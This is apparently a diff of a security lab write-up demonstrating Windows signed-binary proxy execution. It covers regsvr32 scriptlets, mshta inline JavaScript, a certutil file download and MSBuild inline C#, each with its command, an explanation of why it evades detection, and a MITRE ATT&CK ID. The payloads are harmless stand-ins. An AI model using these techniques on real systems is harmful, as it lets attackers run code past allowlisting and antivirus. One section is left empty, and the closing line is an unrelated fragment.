@@ -274,7 +274,8 @@ del C:\temp\secret.txt,C:\temp\secret.b64,C:\temp\decoded.txt
 
 3. regsvr32.exe
 
-* Commands:
+
+* Write the script line by line:
 ````
 @'
 <?xml version="1.0"?>
@@ -290,6 +291,7 @@ del C:\temp\secret.txt,C:\temp\secret.b64,C:\temp\decoded.txt
 '@ | Set-Content -Path C:\temp\demo.sct -Encoding ascii
 ````
 
+* Command:
 ````
 regsvr32.exe /s /u /i:C:\temp\demo.sct scrobj.dll
 ````
@@ -297,6 +299,113 @@ regsvr32.exe /s /u /i:C:\temp\demo.sct scrobj.dll
 * Screenshot:
 <img width="876" height="831" alt="image" src="https://github.com/user-attachments/assets/0828b238-6d44-4fe0-9fc6-8aacf383bffc" />
 
+
+* Why it evades detection:
+
+**regsvr32.exe** is a signed, native Microsoft binary whose legitimate job is registering DLLs, so it's trusted and typically allowlisted. Application-allowlisting rules that block unknown executables wave it through.
+
+* MITRE ATT&CK: T1218.010 (System Binary Proxy Execution: Regsvr32)
+
+* Clean up the test:
+````
+del C:\temp\demo.sct
+````
+
+***
+
+
+4. mshta.exe
+
+* Command:
+````
+mshta.exe "javascript:new ActiveXObject('WScript.Shell').Run('calc.exe');close();"
+````
+
+Screenshot:
+<img width="1188" height="598" alt="image" src="https://github.com/user-attachments/assets/cb547519-bdb2-4c19-9ff0-95b6b08fdea5" />
+
+
+
+* Why it evades detection:
+
+**mshta.exe** is a signed, native Microsoft binary meant to run HTML Applications (.hta), so it's trusted and typically allowlisted. In this form the entire script is passed inline on the command line, so nothing is written to disk. There's also no file artifact for antivirus or a file-scanner to find, making it a genuinely fileless technique.
+
+* MITRE ATT&CK: T1218.005 (System Binary Proxy Execution: Mshta)
+
+
+* Nothing to clean up/delete because the script wrote no files
+
+
+***
+
+5. certutil.exe - file download
+
+* Commands:
+````
+certutil.exe -urlcache -split -f "https://example.com/" C:\temp\certutil_test.html
+````
+
+````
+type C:\temp\certutil_test.html
+````
+
+
+* Screenshot:
+<img width="1166" height="265" alt="image" src="https://github.com/user-attachments/assets/3eed244b-f9fb-4377-881c-8f4622693f41" />
+
+
+* Why it evades detection:
+
+The process is trusted/signed and the traffic looks like an ordinary web request from a legitimate Windows tool.
+
+* MITRE: T1105 (Ingress Tool Transfer)
+
+
+* Clean up the test:
+````
+del C:\temp\certutil_test.html
+````
+
+````
+certutil.exe -urlcache * delete
+````
+
+
+***
+
+6. msbuild
+
+* Write Script line by line:
+````
+@'
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <Target Name="Demo">
+    <DemoTask />
+  </Target>
+  <UsingTask TaskName="DemoTask" TaskFactory="CodeTaskFactory"
+    AssemblyFile="C:\Windows\Microsoft.NET\Framework\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll">
+    <Task>
+      <Code Type="Fragment" Language="cs">
+        <![CDATA[
+          System.Console.WriteLine("LOLBin demo: MSBuild compiled and ran inline C#.");
+        ]]>
+      </Code>
+    </Task>
+  </UsingTask>
+</Project>
+'@ | Set-Content -Path C:\temp\demo.xml -Encoding ascii
+````
+
+* Command:
+````
+C:\Windows\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe C:\temp\demo.xml
+````
+
+* Why it evades detection:
+
+
+* Screenshot:
+<img width="1082" height="644" alt="image" src="https://github.com/user-attachments/assets/2f01ba45-3e92-49c0-bfce-afaa825a60f9" />
 
 
 That's a useful detection artifact for Task 4: those fake certificate headers around non-certificate data are a tell-tale sign of certutil being abused to encode a payload:
